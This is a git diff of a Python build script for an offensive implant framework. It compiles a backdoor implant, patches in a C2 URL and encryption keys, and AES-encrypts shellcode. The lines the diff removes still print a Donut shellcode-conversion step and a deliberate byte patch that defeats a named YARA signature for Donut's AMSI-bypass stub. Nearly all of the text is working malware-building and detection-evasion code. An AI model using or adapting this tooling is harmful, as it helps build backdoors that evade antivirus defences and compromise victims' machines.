@@ -1,4 +1,4 @@
-# bab/build.py — cargo compilation, binary patching, donut conversion
+# bab/build.py — cargo compilation, binary patching, shellcode packaging
 
 import os
 import shutil
@@ -27,8 +27,6 @@ def _patch_binary(data: bytes, key: bytes, iv: bytes, url: bytes, imp_id: bytes)
     buf[pos:pos + _URL_LEN] = url.ljust(_URL_LEN, b'\x00');    pos += _URL_LEN
     buf[pos:pos + _IMP_LEN] = imp_id.ljust(_IMP_LEN, b'\x00')
     return bytes(buf)
-
-_DONUT_DOCKER_IMAGE = "kalilinux/kali-rolling"
 
 # ── Build steps ───────────────────────────────────────────────────────────────────
 def compile_cargo(label: str) -> bool:
@@ -110,7 +108,7 @@ def encrypt_shellcode_file(input_path: Path, output_path: Path, cfg: dict) -> bo
         return False
     key = cfg["key"].encode().ljust(32, b'\x00')[:32]
     iv  = cfg["iv"].encode().ljust(16,  b'\x00')[:16]
-    raw = patch_donut_bytes(input_path.read_bytes())
+    raw = input_path.read_bytes()
     enc = AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(raw, AES.block_size))
     output_path.parent.mkdir(parents=True, exist_ok=True)
     output_path.write_bytes(enc)
@@ -141,84 +139,6 @@ def patch_implant(cfg: dict) -> bool:
     shutil.copy2(tmp, dest)
     ok(f"backdoors/implant/implant_patched.exe  ({dest.stat().st_size // 1024} KB)")
     return True
-
-# ── Donut stub YARA patch ─────────────────────────────────────────────────────────
-# Windows_Trojan_Donutloader_f40e3759 — 18-byte sequence present in every Donut
-# output that embeds the AMSI bypass patch.  Byte 0 is a length field (6 = write
-# 6 bytes to AmsiScanBuffer).  Changing it to 7 causes Donut to write one extra
-# harmless byte after the 'ret'; the YARA rule no longer matches.
-_DONUT_YARA_SIG = bytes([
-    0x06, 0xB8, 0x03, 0x40, 0x00, 0x80, 0xC3,
-    0x4C, 0x8B, 0x49, 0x10, 0x49, 0x8B, 0x81,
-    0x30, 0x08, 0x00, 0x00,
-])
-
-def patch_donut_bytes(data: bytes) -> bytes:
-    """Return `data` with the Donut YARA stub signature neutralised (in-memory)."""
-    buf = bytearray(data)
-    sig = _DONUT_YARA_SIG
-    for i in range(len(buf) - len(sig) + 1):
-        if buf[i:i + len(sig)] == sig:
-            buf[i] = 0x07     # length field: 6 → 7 (breaks YARA, harmless at runtime)
-            return bytes(buf)
-    return data               # signature not present — nothing to do
-
-def _patch_donut_stub(path: Path) -> bool:
-    original = path.read_bytes()
-    patched  = patch_donut_bytes(original)
-    if patched is original:
-        info("Donut YARA signature not found in output — no patch needed")
-        return True
-    path.write_bytes(patched)
-    sig_offset = original.find(_DONUT_YARA_SIG)
-    ok(f"Donut stub patched at 0x{sig_offset:x}  (Windows_Trojan_Donutloader_f40e3759 neutralised)")
-    return True
-
-
-def _find_donut() -> str | None:
-    """Return path to donut binary: tools/donut build > system PATH."""
-    local = ROOT / "tools" / "donut" / "donut"
-    if local.exists():
-        return str(local)
-    return shutil.which("donut")
-
-def donut_implant() -> bool:
-    section("Donut → shellcode")
-    src = BUILD_DIR / "implant_patched.exe"
-    if not src.exists():
-        err(f"implant_patched.exe not found — patch implant first.\n  (expected at {src})")
-        return False
-    IMPLANT_OUT.mkdir(parents=True, exist_ok=True)
-    out = IMPLANT_OUT / "beacon.bin"
-
-    donut_bin = _find_donut()
-    if donut_bin:
-        if run_cmd([donut_bin, "-i", str(src), "-o", str(out), "-a", "2", "-e", "3", "-b", "1"]):
-            ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
-            return _patch_donut_stub(out)
-        err("donut binary failed.")
-        return False
-
-    if shutil.which("docker"):
-        info(f"donut not found locally — using Docker ({_DONUT_DOCKER_IMAGE}) …")
-        docker_cmd = (
-            "apt-get update -qq && apt-get install -y -qq donut && "
-            "donut -i /build/implant_patched.exe -o /work/backdoors/implant/beacon.bin -a 2 -e 3 -b 1"
-        )
-        if run_cmd([
-            "docker", "run", "--rm",
-            "-v", f"{BUILD_DIR}:/build",
-            "-v", f"{ROOT}:/work",
-            _DONUT_DOCKER_IMAGE,
-            "sh", "-c", docker_cmd,
-        ]):
-            ok(f"backdoors/implant/beacon.bin  ({out.stat().st_size // 1024} KB)")
-            return _patch_donut_stub(out)
-        err("Docker donut run failed.")
-        return False
-
-    err("donut not available. Install donut or Docker — see README.")
-    return False
 
 # ── Compound build helpers ────────────────────────────────────────────────────────
 def build_stager(cfg: dict) -> bool:
